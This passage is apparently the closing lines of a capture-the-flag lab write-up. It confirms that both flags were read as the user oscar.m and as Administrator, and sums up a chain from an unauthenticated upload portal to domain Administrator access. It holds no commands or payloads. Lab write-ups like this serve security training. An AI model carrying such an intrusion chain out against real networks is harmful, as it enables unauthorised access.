+_Final verification: user.txt read as oscar.m and root.txt read as Administrator._
 
 That completed the chain from the unauthenticated upload portal to domain Administrator access and both flags.
